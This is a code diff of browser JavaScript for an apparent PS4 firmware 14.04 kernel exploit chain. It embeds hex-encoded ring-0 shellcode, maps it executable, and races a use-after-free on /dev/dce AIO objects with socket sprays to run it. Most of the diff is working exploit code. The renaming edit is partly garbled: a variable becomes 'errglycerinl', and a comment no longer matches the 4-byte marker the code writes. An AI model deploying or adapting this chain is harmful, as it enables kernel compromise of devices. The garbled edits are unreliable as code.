@@ -72,7 +72,7 @@ const FROM_LANDING = (function () {
    nothing. */
 const SENT_HOME = (function () {
   const want = params.get("afterglow");
-  if (!want || want === "probe" || want === "leak" || want === "hello" || want === "kfind" || want === "kprobe" || want === "routeprobe" || want === "kldprobe" || want === "aio14" || want === "n0va" || want === "prolapse14" || want === "lapse14" || want === "umtx14" || want === "kv14" || FROM_LANDING) return false;
+  if (!want || want === "probe" || want === "leak" || want === "hello" || want === "kfind" || want === "kprobe" || want === "routeprobe" || want === "kldprobe" || want === "aio14" || want === "glycerin" || want === "prolapse14" || want === "lapse14" || want === "umtx14" || want === "kv14" || FROM_LANDING) return false;
   try {
     /* Pin the page to the .fail look: the message lives in #msg, which is
        hidden in log mode, and the URL decides whether log mode is on. */
@@ -248,7 +248,7 @@ function mark(tag, detail) {
      the last one. The bulk of the log is the kernel stage's own `say`,
      which afterglow posts itself. */
   try {
-    if (/^(FW|PRIMITIVE-OK|BASES|PROOF-OK|PROOF-FAIL|GADGET-BAD|STUBS|AG-FAIL|JB-THREW|FW-UNSUPPORTED|HX1400-LIBKERNEL-ALIGN|HELLO|HELLO-FAIL|KFIND|AIO14|AIO14-FAIL|LAPSE14|LAPSE14-FAIL|PROLAPSE|PROLAPSE-FAIL|UMTX14|UMTX14-FAIL|KV14|KV14-FAIL|N0VA|N0VA-FAIL)$/.test(tag)) {
+    if (/^(FW|PRIMITIVE-OK|BASES|PROOF-OK|PROOF-FAIL|GADGET-BAD|STUBS|AG-FAIL|JB-THREW|FW-UNSUPPORTED|HX1400-LIBKERNEL-ALIGN|HELLO|HELLO-FAIL|KFIND|AIO14|AIO14-FAIL|LAPSE14|LAPSE14-FAIL|PROLAPSE|PROLAPSE-FAIL|UMTX14|UMTX14-FAIL|KV14|KV14-FAIL|glycerin|glycerin-FAIL)$/.test(tag)) {
       const x = new XMLHttpRequest();
       x.open("POST", "/api/seed", false);
       x.setRequestHeader("Content-Type", "text/plain;charset=utf-8");
@@ -481,7 +481,7 @@ let mainMf = null,
         params.get("afterglow") === "aio14" ||
         params.get("afterglow") === "umtx14" ||
         params.get("afterglow") === "kv14" ||
-        params.get("afterglow") === "n0va") &&
+        params.get("afterglow") === "glycerin") &&
       PROBE_ONLY_FW.indexOf(fwKey) >= 0;
     if (
       params.get("afterglow") &&
@@ -625,7 +625,7 @@ let mainMf = null,
       ? "patchset-<fw>.bin (afterglow)"
       : "patches/" + (off.kpatch || fwKey.replace(".", "") + ".bin");
     const PAYLOAD_FILE = OWN_KERNEL_STAGE
-      ? "nova.bin|goldhen.bin (per ?mode)"
+      ? "glycerin.bin|goldhen.bin (per ?mode)"
       : off.payload || "payload.bin";
     const needPatch = OWN_KERNEL_STAGE ? [] : ["k_sysent_661", "k_jmp_rsi"].filter(
       (k) => off[k] === undefined,
@@ -1085,14 +1085,14 @@ let mainMf = null,
         const tid = val(sc(SYS.thr_self));
         const e = callAddr(errorFn, []);
         const errnoPtr = new int64(e.lo, e.hi);
-        const errnoVal = p.read4(errnoPtr) | 0;
+        const errglycerinl = p.read4(errnoPtr) | 0;
         const hello = "HELLO FROM PS4 14.04 VIA NATIVE WRITE\n";
         const bytes = new Uint8Array(hello.length);
         for (let i = 0; i < hello.length; i++) bytes[i] = hello.charCodeAt(i) & 0xff;
         keepAlive.push(bytes);
         const wrote = val(sc(SYS.write, 1, bufAddr(bytes.buffer), bytes.length));
         mark("HELLO", "native pid=" + pid + " uid=" + uid + " ppid=" + ppid + " tid=" + tid);
-        mark("HELLO", "write(1) ret=" + (wrote | 0) + " errno=" + errnoVal + " text=\"" + hello.trim() + "\"");
+        mark("HELLO", "write(1) ret=" + (wrote | 0) + " errno=" + errglycerinl + " text=\"" + hello.trim() + "\"");
         mark("HELLO", "libkernel " + libkernelBase + " " + hex(libkernelBase, 16));
         mark("HELLO", "libwebkit " + webkitBase + " " + hex(webkitBase, 16));
         try {
@@ -1106,15 +1106,15 @@ let mainMf = null,
       return;
     }
 
-    if (params.get("afterglow") === "n0va") {
-      /* n0va 14.04 chain entry - no user payload yet.
-         n0va.bin is embedded as hex, mapped RWX, and reached through a
+    if (params.get("afterglow") === "glycerin") {
+      /* glycerin 14.04 chain entry - no user payload yet.
+         glycerin.bin is embedded as hex, mapped RWX, and reached through a
          landing pad whose address fills the 126-socket reclaim body.  The
-         landing pad writes N0VA to the sink, calls n0va.bin (ring 0), then
+         landing pad writes glycerin to the sink, calls glycerin.bin (ring 0), then
          writes RAN0 after it returns.  If RAN0 lands, the real chain ran
          and returned.  The AIO is freed by closing /dev/dce while it is
          still live, then the spray reclaims the freed 128-byte object. */
-      const A = function (line) { mark("N0VA", line); };
+      const A = function (line) { mark("glycerin", line); };
       const rb = function (n) {
         var b = new ArrayBuffer(n);
         keepAlive.push(b);
@@ -1145,7 +1145,7 @@ let mainMf = null,
           p.write8(addr.add32(i), new int64(lo >>> 0, hi >>> 0));
         }
       };
-      const N0VA_HEX = "b9820000c00f3248c1e22089c04809c2488d8a40feffff0f20c04825fffffeff0f22c0b8eb040000beeb040000bf90e9ffff41b8eb000000668981637c1b00b8eb04000041b9eb00000041baeb000000668981bcce2f0041bbeb000000b890e9ffff66c781b40a0000ff264881c2f40800006689b1737c1b006689b9937c1b0066448981048b6200c681cd0a0000ebc6819dda2b00ebc681e1da2b00ebc6815ddb2b00ebc681a1db2b00ebc6814ddd2b00ebc681fde12b00ebc681cde22b00eb66448989ef936200c7819004000000000000c681c2040000eb66448991b904000066448999b5040000c68136233900eb66898124771b00c781d87c1b0090e93c01c78190e73b004831c0c3c681daae1f0037c681ddae1f0037c781802d100102000000488991882d1001c781ac2d1001010000000f20c0480d000001000f22c00f20c04825fffffeff0f22c0b8eb480000ba040000004531c04531c9be05000000668981a1571200b8eb060000bf05000000668981e357120041ba0100000048b84183bfa00400000041bb01000000488981eb571200b804000000668981fd571200b8498bffffc781f9571200498b87d0c681ff57120000c78106581200498bb7b06689910a581200c6810c58120000c7811e581200498b87406689b122581200c6812458120000c7812b581200498bb7206689b92f581200c6813158120000c78143581200498dbfc06644898147581200c6814958120000c7814f581200498dbfe06644898953581200c6815558120000c78162581200498dbf006644899166581200c6816858120000c7816e581200498dbf206644899972581200c68174581200006689817f581200c68181581200ff0f20c0480d000001000f22c031c0c3";
+      const glycerin_HEX = "b9820000c00f3248c1e22089c04809c2488d8a40feffff0f20c04825fffffeff0f22c0b8eb040000beeb040000bf90e9ffff41b8eb000000668981637c1b00b8eb04000041b9eb00000041baeb000000668981bcce2f0041bbeb000000b890e9ffff66c781b40a0000ff264881c2f40800006689b1737c1b006689b9937c1b0066448981048b6200c681cd0a0000ebc6819dda2b00ebc681e1da2b00ebc6815ddb2b00ebc681a1db2b00ebc6814ddd2b00ebc681fde12b00ebc681cde22b00eb66448989ef936200c7819004000000000000c681c2040000eb66448991b904000066448999b5040000c68136233900eb66898124771b00c781d87c1b0090e93c01c78190e73b004831c0c3c681daae1f0037c681ddae1f0037c781802d100102000000488991882d1001c781ac2d1001010000000f20c0480d000001000f22c00f20c04825fffffeff0f22c0b8eb480000ba040000004531c04531c9be05000000668981a1571200b8eb060000bf05000000668981e357120041ba0100000048b84183bfa00400000041bb01000000488981eb571200b804000000668981fd571200b8498bffffc781f9571200498b87d0c681ff57120000c78106581200498bb7b06689910a581200c6810c58120000c7811e581200498b87406689b122581200c6812458120000c7812b581200498bb7206689b92f581200c6813158120000c78143581200498dbfc06644898147581200c6814958120000c7814f581200498dbfe06644898953581200c6815558120000c78162581200498dbf006644899166581200c6816858120000c7816e581200498dbf206644899972581200c68174581200006689817f581200c68181581200ff0f20c0480d000001000f22c031c0c3";
 
       try {
         A("start - chain");
@@ -1160,8 +1160,8 @@ let mainMf = null,
         var dceFd = sc(SYS.open, bufAddr(dcePath), 2, 0).i32;
         A("dce fd=" + dceFd);
         if (dceFd < 0) {
-          mark("N0VA-FAIL", "dce open errno=" + errno());
-          state("n0va: /dev/dce open failed", "fail");
+          mark("glycerin-FAIL", "dce open errno=" + errno());
+          state("glycerin: /dev/dce open failed", "fail");
           finishUI(false);
           return;
         }
@@ -1175,8 +1175,8 @@ let mainMf = null,
         }
         A("sockets=" + socks.length);
         if (socks.length < 32) {
-          mark("N0VA-FAIL", "socket pool too small errno=" + errno());
-          state("n0va: socket pool failed", "fail");
+          mark("glycerin-FAIL", "socket pool too small errno=" + errno());
+          state("glycerin: socket pool failed", "fail");
           finishUI(false);
           return;
         }
@@ -1188,27 +1188,27 @@ let mainMf = null,
         A("sink=" + sinkAddr.low.toString(16) + ":" +
           sinkAddr.hi.toString(16));
 
-        /* decode the embedded n0va.bin */
-        var blob = new Uint8Array(N0VA_HEX.length >> 1);
+        /* decode the embedded glycerin.bin */
+        var blob = new Uint8Array(glycerin_HEX.length >> 1);
         for (var hi2 = 0; hi2 < blob.length; hi2++)
-          blob[hi2] = parseInt(N0VA_HEX.substr(hi2 * 2, 2), 16);
-        A("n0va hex len=" + N0VA_HEX.length + " bytes=" + blob.length);
+          blob[hi2] = parseInt(glycerin_HEX.substr(hi2 * 2, 2), 16);
+        A("glycerin hex len=" + glycerin_HEX.length + " bytes=" + blob.length);
 
-        /* map n0va plus the landing pad */
+        /* map glycerin plus the landing pad */
         var entryAddr = sinkAddr;
-        var n0vaAddr = null;
+        var glycerinAddr = null;
         if (blob.length === 641) {
           var m = sc(SYS.mmap, 0, 0x2000, 7, 0x1002, -1, 0);
           if (m.i32 === -1) {
             A("mmap failed errno=" + errno());
           } else {
             var base = new int64(m.lo, m.hi);
-            n0vaAddr = base.add32(0x100);
-            copyAt(n0vaAddr, blob);
+            glycerinAddr = base.add32(0x100);
+            copyAt(glycerinAddr, blob);
 
             /* landing pad:
-                 mov rax, sink; mov dword [rax], "N0VA"
-                 mov rax, n0va; call rax
+                 mov rax, sink; mov dword [rax], "glycerin"
+                 mov rax, glycerin; call rax
                  mov rax, sink; mov dword [rax+4], "RAN0"
                  ret */
             var pad = new Uint8Array(46);
@@ -1219,8 +1219,8 @@ let mainMf = null,
             pad[10] = 0xC7; pad[11] = 0x00;
             pdv.setUint32(12, 0x4156304E, true);
             pad[16] = 0x48; pad[17] = 0xB8;
-            pdv.setUint32(18, n0vaAddr.low >>> 0, true);
-            pdv.setUint32(22, n0vaAddr.hi >>> 0, true);
+            pdv.setUint32(18, glycerinAddr.low >>> 0, true);
+            pdv.setUint32(22, glycerinAddr.hi >>> 0, true);
             pad[26] = 0xFF; pad[27] = 0xD0;
             pad[28] = 0x48; pad[29] = 0xB8;
             pdv.setUint32(30, sinkAddr.low >>> 0, true);
@@ -1231,7 +1231,7 @@ let mainMf = null,
             copyAt(base, pad);
 
             entryAddr = base;
-            A("n0va mapped=" + n0vaAddr.toString(16) +
+            A("glycerin mapped=" + glycerinAddr.toString(16) +
               " entry=" + base.toString(16));
           }
         }
@@ -1324,10 +1324,10 @@ let mainMf = null,
           sc(SYS.close, drainSocks[di]);
         A("drain=" + drainSocks.length + " fill=" + drainFill + " released");
 
-        var N0VA_ATTEMPTS = 24;
+        var glycerin_ATTEMPTS = 24;
         var won = false;
         if (!norace && preRv === 0) {
-          for (var att = 0; att < N0VA_ATTEMPTS && !won; att++) {
+          for (var att = 0; att < glycerin_ATTEMPTS && !won; att++) {
             var dFd = sc(SYS.open, bufAddr(dcePath), 2, 0).i32;
             if (dFd < 0) { A("att" + att + " dce-fail"); continue; }
 
@@ -1382,7 +1382,7 @@ let mainMf = null,
               A("HIT att" + att + " id=" + aioId +
                 " del=0x" + (delSt >>> 0).toString(16) +
                 " spray=" + spOk + " poll=0x" + pollV.toString(16) +
-                " " + (ran ? "RAN0" : "N0VA-ENTERED"));
+                " " + (ran ? "RAN0" : "glycerin-ENTERED"));
             } else {
               A("att" + att + " id=" + aioId +
                 " del=0x" + (delSt >>> 0).toString(16) +
@@ -1396,13 +1396,13 @@ let mainMf = null,
           }
         }
 
-        A("done won=" + won + " attempts=" + N0VA_ATTEMPTS);
-        state("n0va: " + (won ? "CHAIN HIT" : "no entry"),
+        A("done won=" + won + " attempts=" + glycerin_ATTEMPTS);
+        state("glycerin: " + (won ? "CHAIN HIT" : "no entry"),
           won ? "ok" : "fail");
         A("done - do not close browser; full power off");
       } catch (eN) {
-        mark("N0VA-FAIL", eN && eN.message ? eN.message : String(eN));
-        state("n0va FAIL", "fail");
+        mark("glycerin-FAIL", eN && eN.message ? eN.message : String(eN));
+        state("glycerin FAIL", "fail");
       }
       finishUI(true, true);
       try { history.replaceState(null, "", "../recon/"); } catch (e) {}
@@ -1727,7 +1727,7 @@ let mainMf = null,
          [8]==page and [12]==0. If the plant returns 0 and exactly one
          victim is held, the dce kqfilter primitive exists on 14.04 and
          stage 3 is the next run. EINVAL/ENOENT closes the lane and leaves
-         the n0va AIO branch as the only in-tree path.
+         the glycerin AIO branch as the only in-tree path.
 
          Read-only with respect to kernel text: no kernel write, no patch. */
       const A = function (line) { mark("KV14", line); };
